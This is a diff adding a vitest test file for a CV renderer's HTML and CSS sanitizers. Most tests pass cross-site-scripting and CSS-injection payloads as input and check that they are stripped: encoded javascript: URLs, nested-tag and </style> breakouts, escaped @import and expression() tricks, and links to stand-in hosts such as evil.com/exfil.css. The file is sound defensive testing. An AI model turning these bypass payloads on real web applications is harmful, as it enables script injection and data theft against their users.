@@ -1,0 +1,440 @@
+import { describe, expect, it } from 'vitest';
+import {
+  createDefaultCvDesign,
+  createEmptyCvContent,
+  escapeHtml,
+  renderCvHtml,
+  sanitizeCss,
+  sanitizeRichText,
+  type CvRenderInput,
+} from '../src/index.js';
+
+function makeSampleCv(): CvRenderInput {
+  const content = createEmptyCvContent();
+  content.personal = {
+    fullName: 'Ada Lovelace',
+    headline: 'Staff Software Engineer',
+    email: 'ada@example.com',
+    phone: '+1-555-0100',
+    location: 'London, UK',
+    website: 'https://ada.dev',
+    linkedin: 'https://linkedin.com/in/ada',
+    github: 'https://github.com/ada',
+    photoUrl: '',
+  };
+  content.summary = '<p>Built <strong>analytical</strong> engines with <a href="https://ada.dev">docs</a>.</p>';
+  content.experience = [
+    {
+      id: 'exp-1',
+      company: 'Babbage Labs',
+      role: 'Lead Architect',
+      location: 'London',
+      startDate: '2022-01',
+      endDate: 'Present',
+      current: true,
+      summary: 'Led <em>compiler</em> design',
+      highlights: ['Cut latency by 40%', 'Mentored 8 engineers'],
+    },
+    {
+      id: 'exp-2',
+      company: 'Royal Society',
+      role: 'Research Engineer',
+      location: 'London',
+      startDate: '2019-06',
+      endDate: '2021-12',
+      current: false,
+      summary: 'Published formal algorithms',
+      highlights: [],
+    },
+  ];
+
+  return {
+    title: 'Ada Lovelace — CV',
+    design: createDefaultCvDesign(),
+    content,
+  };
+}
+
+describe('escapeHtml', () => {
+  it('escapes HTML special characters', () => {
+    expect(escapeHtml(`<script>"a" & 'b'</script>`)).toBe(
+      '&lt;script&gt;&quot;a&quot; &amp; &#39;b&#39;&lt;/script&gt;',
+    );
+  });
+});
+
+describe('sanitizeRichText', () => {
+  it('preserves allowlisted formatting tags and safe links', () => {
+    const input =
+      '<p>Hello <b>bold</b> <strong>strong</strong> <i>italic</i> <em>em</em> <u>u</u><br />' +
+      '<ul><li>Item <a href="https://example.com/cv" onclick="alert(1)">Link</a></li></ul>' +
+      '<a href="mailto:ada@example.com">Email</a></p>';
+
+    const output = sanitizeRichText(input);
+    expect(output).toContain('<b>bold</b>');
+    expect(output).toContain('<strong>strong</strong>');
+    expect(output).toContain('<i>italic</i>');
+    expect(output).toContain('<em>em</em>');
+    expect(output).toContain('<u>u</u>');
+    expect(output).toContain('<br>');
+    expect(output).toContain('<ul><li>Item <a href="https://example.com/cv" rel="noopener noreferrer" target="_blank">Link</a></li></ul>');
+    expect(output).toContain('<a href="mailto:ada@example.com" rel="noopener noreferrer" target="_blank">Email</a>');
+    expect(output).not.toContain('onclick');
+  });
+
+  it('strips scripts, iframes, styles, event handlers, and javascript/data URLs', () => {
+    const payload =
+      '<p onmouseover="steal()">Safe</p>' +
+      '<script>alert("xss")</script>' +
+      '<iframe src="https://evil.example">fallback</iframe>' +
+      '<style>body{display:none}</style>' +
+      '<img src=x onerror="alert(1)" />' +
+      '<a href="javascript:alert(1)">Bad JS</a>' +
+      '<a href="&#106;avascript:alert(2)">Encoded JS</a>' +
+      '<a href="&#9999999999;javascript:alert(4)">Overflow Entity</a>' +
+      '<a href="data:text/html,<script>alert(3)</script>">Bad Data</a>';
+
+    const output = sanitizeRichText(payload);
+    expect(output).toContain('<p>Safe</p>');
+    expect(output).not.toMatch(/<script/i);
+    expect(output).not.toContain('alert(');
+    expect(output).not.toMatch(/<iframe/i);
+    expect(output).not.toMatch(/<style/i);
+    expect(output).not.toMatch(/<img/i);
+    expect(output).not.toMatch(/onmouseover|onerror/i);
+    expect(output).not.toMatch(/javascript:/i);
+    expect(output).not.toMatch(/data:text\/html/i);
+  });
+
+  it('blocks nested tag reconstruction bypasses', () => {
+    const nestedScript = sanitizeRichText('<<span>script>alert(1)</<span>script>');
+    expect(nestedScript).not.toMatch(/<script/i);
+    expect(nestedScript).not.toMatch(/<\/script/i);
+
+    const nestedImg = sanitizeRichText('<<span>img src=x onerror=alert(1)>');
+    expect(nestedImg).not.toMatch(/<img/i);
+  });
+
+  it('escapes unclosed tags so they cannot break out into surrounding markup', () => {
+    const unclosed = '<img src=x onerror=alert(1) data-x="';
+    const sanitized = sanitizeRichText(unclosed);
+    expect(sanitized).not.toContain('<');
+
+    const cv = makeSampleCv();
+    cv.content.summary = unclosed;
+    const html = renderCvHtml(cv, {
+      html: '<section>{{{summary}}}</section><div class="next"></div>',
+      css: '',
+    });
+    expect(html).not.toMatch(/<img\b/i);
+    expect(html).toContain('<section>&lt;img');
+    expect(html).toContain('</section><div class="next"></div>');
+  });
+});
+
+describe('sanitizeCss', () => {
+  it('blocks style breakout, expression(), javascript:, and untrusted @import', () => {
+    const hostileCss = [
+      "@import url('https://evil.example/steal.css');",
+      "@import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;700&display=swap');",
+      '.x { width: expression(alert(1)); background: url(javascript:alert(2)); }',
+      'h1 { color: var(--cv-accent); }',
+      '</style><script>alert(3)</script><style>',
+      '</st</style>yle>body { color: red; }',
+    ].join('\n');
+
+    const safe = sanitizeCss(hostileCss);
+    expect(safe).toContain('https://fonts.googleapis.com/css2?family=Inter:wght@400;700&display=swap');
+    expect(safe).toContain('h1 { color: var(--cv-accent); }');
+    expect(safe).not.toContain('evil.example');
+    expect(safe).not.toMatch(/expression\s*\(/i);
+    expect(safe).not.toMatch(/javascript\s*:/i);
+    expect(safe).not.toMatch(/<\/\s*style/i);
+    expect(safe).not.toMatch(/<script/i);
+  });
+
+  it('blocks comment, tag, protocol-spliced, and deeply nested </style> breakouts', () => {
+    const payloads = [
+      '</st<!--yle><img src=x onerror=alert(1)>',
+      '</st<script>yle><img src=x onerror=alert(1)>',
+      '</stjavascript:yle><img src=x onerror=alert(1)>',
+      `${'</st'.repeat(6)}</style>${'yle>'.repeat(6)}body { color: red; }`,
+    ];
+
+    for (const payload of payloads) {
+      const safe = sanitizeCss(payload);
+      expect(safe).not.toMatch(/<\/\s*style/i);
+      expect(safe).not.toMatch(/<img/i);
+      expect(safe).not.toContain('<');
+    }
+
+    const deeplyNestedSafe = sanitizeCss(payloads[3] ?? '');
+    expect(deeplyNestedSafe).toContain('body { color: red; }');
+  });
+
+  it('blocks whitespace-free @import bypasses while keeping Google Fonts @import and child selectors', () => {
+    const doubleQuoted = sanitizeCss('@import"https://evil.com/exfil.css";');
+    expect(doubleQuoted).not.toContain('evil.com');
+    expect(doubleQuoted).not.toMatch(/@import/i);
+
+    const singleQuoted = sanitizeCss("@import'https://evil.com/exfil.css';");
+    expect(singleQuoted).not.toContain('evil.com');
+    expect(singleQuoted).not.toMatch(/@import/i);
+
+    const allowed = sanitizeCss(
+      "@import url('https://fonts.googleapis.com/css2?family=Inter&display=swap');\n.job > h2 { color: red; }",
+    );
+    expect(allowed).toContain(
+      "@import url('https://fonts.googleapis.com/css2?family=Inter&display=swap');",
+    );
+    expect(allowed).toContain('.job > h2 { color: red; }');
+  });
+
+  it('decodes CSS backslash escapes before blocking @import, javascript:, and behavior:', () => {
+    const payloads = [
+      '@\\69 mport "https://evil.com/exfil.css";',
+      '@\\import "https://evil.com/exfil.css";',
+      '@im\\70 ort url("https://evil.com/x.css");',
+      'a { background: url(javascript\\3a alert(1)); }',
+      'a { b\\65 havior: url(evil.htc); }',
+      'a { -\\6d oz-binding: url("https://evil.com/x.xml"); }',
+      'a { width: e\\78 pression(alert(1)); }',
+    ];
+
+    for (const payload of payloads) {
+      const safe = sanitizeCss(payload);
+      expect(safe).not.toContain('evil.com');
+      expect(safe).not.toContain('evil.htc');
+      expect(safe).not.toMatch(/@import/i);
+      expect(safe).not.toMatch(/javascript\s*:/i);
+      expect(safe).not.toMatch(/behavior\s*:/i);
+      expect(safe).not.toMatch(/-moz-binding\s*:/i);
+      expect(safe).not.toMatch(/expression\s*\(/i);
+    }
+
+    expect(sanitizeCss('a { content: "\\0 \\110000 "; }')).toContain('\uFFFD');
+
+    const validFonts = sanitizeCss(
+      "@import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&display=swap');",
+    );
+    expect(validFonts).toContain(
+      "@import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&display=swap');",
+    );
+  });
+});
+
+describe('renderCvHtml', () => {
+  it('renders escaped values, sanitized rich text, loops, nested loops, and inverted sections', () => {
+    const cv = makeSampleCv();
+    cv.content.personal.fullName = 'Ada <script>alert(1)</script> Lovelace';
+    cv.content.summary = '<p>Expert in <strong>systems</strong><script>evil()</script></p>';
+
+    const template = {
+      html: [
+        '<article>',
+        '<h1>{{personal.fullName}}</h1>',
+        '<section class="summary">{{{summary}}}</section>',
+        '{{#experience}}',
+        '<div class="job"><h2>{{role}} @ {{company}}</h2>',
+        '{{#highlights}}<ul><li>{{.}}</li></ul>{{/highlights}}',
+        '{{^highlights}}<p class="no-bullets">No highlights</p>{{/highlights}}',
+        '</div>',
+        '{{/experience}}',
+        '{{^education}}<p class="empty-edu">No education listed</p>{{/education}}',
+        '</article>',
+      ].join(''),
+      css: '.job > h2 { color: var(--cv-accent); }',
+    };
+
+    const html = renderCvHtml(cv, template);
+
+    expect(html).toContain('Ada &lt;script&gt;alert(1)&lt;/script&gt; Lovelace');
+    expect(html).toContain('<section class="summary"><p>Expert in <strong>systems</strong></p></section>');
+    expect(html).not.toContain('evil()');
+    expect(html).toContain('<h2>Lead Architect @ Babbage Labs</h2>');
+    expect(html).toContain('<li>Cut latency by 40%</li>');
+    expect(html).toContain('<li>Mentored 8 engineers</li>');
+    expect(html).toContain('<h2>Research Engineer @ Royal Society</h2>');
+    expect(html).toContain('<p class="no-bullets">No highlights</p>');
+    expect(html).toContain('<p class="empty-edu">No education listed</p>');
+  });
+
+  it('injects design CSS custom properties and omits @page when forPdf is false', () => {
+    const cv = makeSampleCv();
+    cv.design.accentColor = '#0F766E';
+    cv.design.fontFamily = 'Merriweather';
+    cv.design.fontScale = 1.1;
+    cv.design.lineHeight = 1.6;
+    cv.design.sectionGap = 20;
+
+    const html = renderCvHtml(cv, { html: '<div>{{personal.fullName}}</div>', css: '' });
+
+    expect(html).toContain('--cv-accent: #0F766E;');
+    expect(html).toContain("--cv-font: 'Merriweather'");
+    expect(html).toContain('--cv-scale: 1.1;');
+    expect(html).toContain('--cv-line-height: 1.6;');
+    expect(html).toContain('--cv-section-gap: 20px;');
+    expect(html).not.toContain('@page');
+  });
+
+  it('injects A4 @page print rules when options.forPdf is true', () => {
+    const cv = makeSampleCv();
+    const html = renderCvHtml(
+      cv,
+      { html: '<div>{{personal.fullName}}</div>', css: 'div { color: var(--cv-accent); }' },
+      { forPdf: true },
+    );
+
+    expect(html).toContain('@page');
+    expect(html).toContain('size: A4 portrait;');
+    expect(html).toContain('print-color-adjust: exact;');
+  });
+
+  it('hides sections listed in design.hiddenSections', () => {
+    const cv = makeSampleCv();
+    cv.design.hiddenSections = ['experience'];
+
+    const html = renderCvHtml(cv, {
+      html: '{{#experience}}<p>{{company}}</p>{{/experience}}{{^experience}}<p>Hidden</p>{{/experience}}',
+      css: '',
+    });
+
+    expect(html).not.toContain('Babbage Labs');
+    expect(html).toContain('<p>Hidden</p>');
+  });
+
+  it('strips malicious script tags from untrusted template HTML and CSS', () => {
+    const cv = makeSampleCv();
+    const html = renderCvHtml(cv, {
+      html: '<div>{{personal.fullName}}</div><script>alert("tpl")</script>',
+      css: '</style><script>alert("css")</script><style>div{color:black;}',
+    });
+
+    expect(html).not.toContain('alert("tpl")');
+    expect(html).not.toContain('alert("css")');
+    expect(html).toContain('div{color:black;}');
+  });
+
+  it('blocks Mustache-split scripts, deeply nested template scripts, iframes, and inline handlers', () => {
+    const cv = makeSampleCv();
+    const sixDeepScript =
+      `${'<scr'.repeat(6)}<script></script>${'ipt>'.repeat(6)}alert("deep")` +
+      `${'</scr'.repeat(6)}<script></script>${'ipt>'.repeat(6)}`;
+
+    const html = renderCvHtml(cv, {
+      html: [
+        '<div onclick="alert(2)">{{personal.fullName}}</div>',
+        '<scr{{nonexistent}}ipt>alert("mustache")</scr{{nonexistent}}ipt>',
+        sixDeepScript,
+        '<iframe src="https://evil.example"></iframe>',
+      ].join(''),
+      css: '',
+    });
+
+    expect(html).toContain('Ada Lovelace');
+    expect(html).not.toMatch(/<script/i);
+    expect(html).not.toContain('alert("mustache")');
+    expect(html).not.toContain('alert("deep")');
+    expect(html).not.toMatch(/<iframe/i);
+    expect(html).not.toMatch(/onclick/i);
+  });
+
+  it('strips quote-adjacent and quote-embedded-gt event handlers in template HTML', () => {
+    const cv = makeSampleCv();
+    const html = renderCvHtml(cv, {
+      html: [
+        '<img src="x"onerror="alert(1)">',
+        '<svg x="1"onload="alert(1)"></svg>',
+        '<img title=">" onerror="alert(1)" src="x">',
+        '<div title=\'>\' onclick=\'alert(1)\'>Safe</div>',
+      ].join(''),
+      css: '',
+    });
+
+    expect(html).toContain('Safe');
+    expect(html).not.toMatch(/\bon(?:error|load|click)\s*=/i);
+    expect(html).not.toContain('alert(1)');
+  });
+
+  it('strips dangerous URL schemes and style/link/meta/base tags from template HTML', () => {
+    const cv = makeSampleCv();
+    const html = renderCvHtml(cv, {
+      html: [
+        '<a href="javascript:alert(1)">click</a>',
+        '<a href="&#106;avascript:alert(2)">encoded</a>',
+        '<a href="vbscript:msgbox(1)">vb</a>',
+        '<a href="data:text/html,<script>alert(3)</script>">data</a>',
+        '<form><button formaction="javascript:alert(4)">go</button></form>',
+        '<svg><a xlink:href="javascript:alert(5)">svg</a></svg>',
+        '<style>@import "https://evil.com/x.css";</style>',
+        '<link rel="stylesheet" href="https://evil.com/x.css">',
+        '<link title=">" rel="stylesheet" href="https://evil.com/gt.css">',
+        '<img src="javascript:alert(6)">',
+        '<meta http-equiv="refresh" content="0;url=https://evil.com">',
+        '<base href="https://evil.com/">',
+        '<a href="https://example.com">ok</a>',
+      ].join(''),
+      css: '',
+    });
+
+    const bodyMatch = html.match(/<body>([\s\S]*)<\/body>/i);
+    const body = bodyMatch?.[1] ?? '';
+
+    expect(body).toContain('click');
+    expect(body).toContain('href="https://example.com"');
+    expect(body).not.toMatch(/javascript:/i);
+    expect(body).not.toMatch(/vbscript:/i);
+    expect(body).not.toMatch(/data:text\/html/i);
+    expect(body).not.toContain('evil.com');
+    expect(body).not.toMatch(/<style\b/i);
+    expect(body).not.toMatch(/<link\b/i);
+    expect(body).not.toMatch(/<meta\b/i);
+    expect(body).not.toMatch(/<base\b/i);
+  });
+
+  it('blocks unclosed mustache attribute bypasses, non-alnum HTML5 tags, and form action javascript URLs', () => {
+    const cv = makeSampleCv();
+    const html = renderCvHtml(cv, {
+      html: [
+        '<img a{{ src="x" onerror="alert(1)">',
+        '<div a{{><img src="x" onerror="alert(2)"><a href="javascript:alert(3)">x</a></div>',
+        '<x_y autofocus tabindex="0" onfocus="alert(4)">hi</x_y>',
+        '<x.y onclick="alert(5)">ok</x.y>',
+        '<form action="javascript:alert(6)"><button>Go</button></form>',
+      ].join(''),
+      css: '',
+    });
+
+    const bodyMatch = html.match(/<body>([\s\S]*)<\/body>/i);
+    const body = bodyMatch?.[1] ?? '';
+
+    expect(body).toContain('hi');
+    expect(body).toContain('ok');
+    expect(body).toContain('Go');
+    expect(body).not.toMatch(/\bon(?:error|focus|click)\s*=/i);
+    expect(body).not.toMatch(/javascript:/i);
+    expect(body).not.toContain('alert(');
+  });
+
+  it('sanitizes HTML5 tag names containing embedded < characters', () => {
+    const cv = makeSampleCv();
+    const html = renderCvHtml(cv, {
+      html: [
+        '<x<1 autofocus tabindex="0" onfocus="alert(1)">alpha</x<1>',
+        '<x< onfocus="alert(3)">beta</x<>',
+        '<a<1 href="javascript:alert(2)">gamma</a<1>',
+      ].join(''),
+      css: '',
+    });
+
+    const bodyMatch = html.match(/<body>([\s\S]*)<\/body>/i);
+    const body = bodyMatch?.[1] ?? '';
+
+    expect(body).toContain('alpha');
+    expect(body).toContain('beta');
+    expect(body).toContain('gamma');
+    expect(body).not.toMatch(/\bonfocus\s*=/i);
+    expect(body).not.toMatch(/javascript:/i);
+    expect(body).not.toContain('alert(');
+  });
+});
